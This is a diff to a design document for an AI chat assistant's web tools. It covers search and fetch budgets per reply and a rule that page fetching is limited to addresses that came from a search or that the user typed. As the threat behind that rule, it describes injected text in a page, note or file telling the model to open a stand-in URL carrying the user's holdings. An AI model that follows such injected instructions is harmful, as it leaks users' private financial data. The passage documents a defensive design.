@@ -13,7 +13,7 @@ attach files, and Mitra holds private context (holdings, notes). A search query 
 - **Our own function tools, for every provider.** `web_search` and `fetch_page` from `lib/ai/research/webTools.ts` (DuckDuckGo HTML and Google News RSS,
   results sanitised and fenced as untrusted text), wrapped by `lib/mitra-chat/webTools.ts`. A provider's built-in search is not used in chat: it cannot always
   be combined with function tools (Gemini is the main case), and one set of tools behaves the same everywhere.
-- **A budget per reply:** 12 searches and 10 pages (raised from 3 and 2 in #542, because the `/ipo` skill needs four searches and several broker pages in one reply and a run with the small budget gave up on whole sections; the chat turn is allowed 15 tool steps and 180 s to match). The tools are built fresh for each request, so the budget and the allow-list below belong to that reply.
+- **A budget per reply:** 12 searches and 10 pages (raised from 3 and 2 in #542, because the `/ipo` skill needs four searches and several broker pages in one reply and a run with the small budget gave up on whole sections; the chat turn is allowed 30 tool steps and 300 s, because some models make one call per step to match). The tools are built fresh for each request, so the budget and the allow-list below belong to that reply.
 - **`fetch_page` opens only an address that came from a search in this reply or that the user typed.** Otherwise text from a page, a note or an attached file
   could tell the model to open `https://example.com/?d=<the user's holdings>` and carry data out in the address. The search query is bound by the prompt
   (public names only, never holdings, amounts or notes); an address is bound by code.
